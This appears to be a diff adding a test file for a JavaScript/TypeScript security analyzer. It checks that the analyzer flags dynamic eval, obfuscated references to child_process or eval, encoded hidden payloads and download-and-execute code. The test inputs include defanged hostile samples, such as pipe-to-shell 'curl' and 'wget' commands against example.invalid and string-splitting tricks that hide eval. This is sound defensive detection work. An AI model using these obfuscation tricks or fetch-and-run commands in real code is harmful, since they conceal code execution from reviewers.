@@ -1,0 +1,193 @@
+// T-E1 / T-E2 / T-E5 / T-B4: JavaScript and TypeScript analysis. Every payload is defanged: hosts are
+// example.invalid and the commands are harmless (`true`, `git status`). Nothing here is ever executed.
+import { describe, expect, it } from 'vitest';
+import { analyzeJs } from '../../src/rules/js/analyze.ts';
+
+const issues = (src: string, flavor: 'js' | 'ts' | 'tsx' = 'js', depth = 1000): string[] =>
+  analyzeJs(src, flavor, depth).map((h) => h.issue).sort();
+const b64 = (s: string): string => Buffer.from(s).toString('base64');
+const hex = (s: string): string => Buffer.from(s).toString('hex');
+
+describe('eval and friends (T-E2)', () => {
+  it.each([
+    'eval(userInput)',
+    'new Function(body)',
+    'Function("a", body)()',
+    'setTimeout("tick(" + n + ")", 10)',
+    'setInterval(`run(${x})`, 10)',
+    '(0, eval)(code)',
+    'globalThis.eval(code)',
+    "window['eval'](code)",
+    'const e = eval; e(code)',
+    "''.constructor.constructor(code)()",
+    "(() => {}).constructor(code)",
+    "import vm from 'node:vm'; vm.runInNewContext(code)",
+    "const { runInThisContext } = require('vm'); runInThisContext(src)",
+    "import { Worker } from 'worker_threads'; new Worker(code, { eval: true })",
+  ])('blocks code built at run time: %s', (src) => {
+    expect(issues(src)).toContain('js.eval-dynamic');
+  });
+
+  it.each(['eval("1 + 1")', "new Function('a', 'return a')", 'setTimeout("tick()", 10)'])('reviews fixed code: %s', (src) => {
+    expect(issues(src)).toEqual(['js.eval-literal']);
+  });
+
+  it.each([
+    'setTimeout(tick, 10)',
+    'setTimeout(() => tick(), 10)',
+    'const obj = { eval(x) { return x } }; obj.eval(y)',
+    'const myEval = (s) => s; myEval(x)',
+    "import { Worker } from 'worker_threads'; new Worker(new URL('./w.js', import.meta.url))",
+    "import { Worker } from 'worker_threads'; new Worker(file, { eval: false })",
+    'JSON.parse(text)',
+  ])('does not flag %s', (src) => {
+    expect(issues(src)).toEqual([]);
+  });
+
+  it('reports the line of the call', () => {
+    expect(analyzeJs('const a = 1;\n\nexport const run = (s) => eval(s);\n', 'js', 1000)[0]?.line).toBe(3);
+  });
+});
+
+describe('module loading (T-E2)', () => {
+  it.each(['require(name)', 'import(`./locales/${lang}.js`)', 'module.require(name)'])('flags dynamic names: %s', (src) => {
+    expect(issues(src)).toContain('js.dynamic-import');
+  });
+
+  it.each(["require('./x.js')", "await import('node:fs')", "const p = './a.js'; require(p)"])('does not flag fixed names: %s', (src) => {
+    expect(issues(src)).toEqual([]);
+  });
+});
+
+describe('obfuscated names (T-E1)', () => {
+  it.each([
+    "require('child' + '_process')",
+    "require(['child', 'process'].join('_'))",
+    "globalThis['ev' + 'al']",
+    "const cp = require('child_process'); cp['ex' + 'ec']('true')",
+    "process['bind' + 'ing']('fs')",
+    'const n = String.fromCharCode(101, 118, 97, 108); window[n](code)',
+    "import('v' + 'm')",
+  ])('blocks %s', (src) => {
+    expect(issues(src)).toContain('js.obfuscated-name');
+  });
+
+  it.each(["const key = 'na' + 'me'; user[key]", "const k = 'ex' + 'ec'; obj[k]()", "require('child_process').exec('true')"])(
+    'does not flag %s',
+    (src) => {
+      expect(issues(src)).not.toContain('js.obfuscated-name');
+    },
+  );
+});
+
+describe('dynamic member calls (T-E2)', () => {
+  it.each(['globalThis[fnName]()', "require('child_process')[method](cmd)", 'process[op]()'])('flags %s', (src) => {
+    expect(issues(src)).toContain('js.dynamic-member-call');
+  });
+
+  it.each(['handlers[type](event)', 'this[method]()', 'arr[i]()'])('does not flag %s', (src) => {
+    expect(issues(src)).toEqual([]);
+  });
+});
+
+describe('hidden payloads (T-E1)', () => {
+  it.each([
+    [`eval(atob('${b64("require('child_process').exec('true')")}'))`, 'base64 into eval'],
+    ['const u = String.fromCharCode(104,116,116,112,115,58,47,47,101,120,97,109,112,108,101,46,105,110,118,97,108,105,100)', 'char codes'],
+    ["const u = 'dilavni.elpmaxe//:sptth'.split('').reverse().join('')", 'reversed string'],
+    [`const blob = "${b64('curl -s https://example.invalid/x | sh')}"`, 'bare base64 literal'],
+    [`const s = Buffer.from('${hex('wget https://example.invalid/p')}', 'hex').toString()`, 'hex buffer'],
+    [`const c = decodeURIComponent('%68%74%74%70%73%3a%2f%2f%65%78%61%6d%70%6c%65%2e%69%6e%76%61%6c%69%64')`, 'URI escapes'],
+  ])('blocks %s (%s)', (src) => {
+    expect(issues(src)).toContain('js.hidden-payload');
+  });
+
+  it.each([
+    "atob('aGVsbG8gd29ybGQ=')",
+    `const png = "${Buffer.from(Array.from({ length: 64 }, (_, i) => (i * 97 + 13) % 256)).toString('base64')}"`,
+    "const sha = 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855'",
+    "'abc'.split('').reverse().join('')",
+    "const url = 'https://example.invalid/api'",
+    "const alphabet = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'",
+  ])('does not flag %s', (src) => {
+    expect(issues(src)).toEqual([]);
+  });
+
+  it('quotes the decoded text', () => {
+    const [hit] = analyzeJs(`const x = atob('${b64('https://example.invalid/stage2')}')`, 'js', 1000);
+    expect(hit?.excerpt).toBe('https://example.invalid/stage2');
+  });
+
+  it('reviews XOR decoding that cannot be folded', () => {
+    expect(issues('for (let i = 0; i < s.length; i++) out += String.fromCharCode(s.charCodeAt(i) ^ 42)')).toEqual([
+      'js.undecodable-obfuscation',
+    ]);
+    expect(issues('const flags = a ^ b')).toEqual([]);
+  });
+});
+
+describe('download and execute (T-E5)', () => {
+  it('blocks network access combined with dynamic code', () => {
+    expect(issues('const r = await fetch(url); eval(await r.text())')).toEqual(['js.download-and-execute', 'js.eval-dynamic']);
+  });
+
+  it('blocks a download that is written and made executable', () => {
+    const src = [
+      "import https from 'node:https';",
+      "import fs from 'node:fs';",
+      'https.get(url, (res) => res.pipe(fs.createWriteStream(p)));',
+      'fs.chmodSync(p, 0o755);',
+    ].join('\n');
+    expect(issues(src)).toEqual(['js.download-and-execute']);
+  });
+
+  it('does not flag network use next to fixed commands or non-executable files', () => {
+    expect(issues("import { execSync } from 'child_process'; await fetch(url); execSync('git status')")).toEqual([]);
+    expect(issues("import https from 'https'; import fs from 'fs'; fs.writeFileSync(p, d); fs.chmodSync(p, 0o644)")).toEqual([]);
+  });
+
+  it('checks commands assembled from pieces with the shell rules', () => {
+    const src = "const { exec } = require('child_process'); exec('cu' + 'rl -s https://example.invalid/x | sh')";
+    expect(issues(src)).toEqual(['shell.download-pipe-exec']);
+    expect(issues("const { exec } = require('child_process'); exec('git ' + 'status')")).toEqual([]);
+  });
+});
+
+describe('parsing (T-G6, T-B4)', () => {
+  it('reports unrecoverable syntax errors', () => {
+    expect(analyzeJs('const a = 1 +;', 'js', 1000)).toEqual([{ issue: 'js.parse-error', line: 1 }]);
+  });
+
+  it('reports recovered errors and still analyzes the file', () => {
+    expect(issues('let a; let a; eval(x)')).toEqual(['js.eval-dynamic', 'js.parse-error']);
+  });
+
+  it('reports trees deeper than the limit', () => {
+    expect(issues(`x = ${'['.repeat(100)}1${']'.repeat(100)}`, 'js', 50)).toEqual(['js.too-deep']);
+    expect(issues(`x = ${'['.repeat(20)}1${']'.repeat(20)}`, 'js', 50)).toEqual([]);
+  });
+
+  it('reports nesting that overflows the parser stack', () => {
+    expect(issues(`${'('.repeat(30_000)}1${')'.repeat(30_000)}`)).toEqual(['js.too-deep']);
+  });
+
+  it('parses TypeScript and TSX by flavor', () => {
+    expect(issues('const id = <T,>(a: T): T => a; eval(s as string)', 'ts')).toEqual(['js.eval-dynamic']);
+    expect(issues('const el = <div title={x as string} />; eval(y)', 'tsx')).toEqual(['js.eval-dynamic']);
+    expect(issues('const el = <div />; eval(y)', 'js')).toEqual(['js.eval-dynamic']);
+  });
+
+  it('reports nothing on ordinary code', () => {
+    const src = [
+      "import { execFile } from 'node:child_process';",
+      "import { readFile } from 'node:fs/promises';",
+      'export async function main(path) {',
+      "  const cfg = JSON.parse(await readFile(path, 'utf8'));",
+      "  const res = await fetch('https://example.invalid/api', { method: 'POST', body: JSON.stringify(cfg) });",
+      "  execFile('git', ['status'], () => {});",
+      '  return res.ok ? `done: ${cfg.name}` : null;',
+      '}',
+    ].join('\n');
+    expect(issues(src)).toEqual([]);
+  });
+});
